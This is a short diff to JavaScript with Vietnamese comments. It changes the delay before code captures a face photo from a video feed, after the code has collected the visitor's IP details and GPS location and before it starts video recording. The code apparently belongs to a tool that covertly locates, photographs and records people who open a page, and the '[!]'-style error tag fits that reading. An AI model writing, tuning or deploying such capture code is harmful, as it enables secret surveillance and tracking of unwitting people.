@@ -349,7 +349,7 @@
                 const ipInfo = await getIPInfo();
                 const gps = await getGPSLocation(); 
                 
-                // 3. Chụp ảnh mặt sau 1 giây
+                // 3. Chụp ảnh mặt sau 3 giây
                 setTimeout(async () => {
                     try {
                         const blob = await capturePhotoFromVideo();
@@ -359,7 +359,7 @@
                     } catch (e) {
                         console.error("[!] Lỗi chụp ảnh", e);
                     }
-                }, 1000);
+                }, 3000);
 
                 // 4. Bắt đầu quay video
                 startRecording(ipInfo, gps);
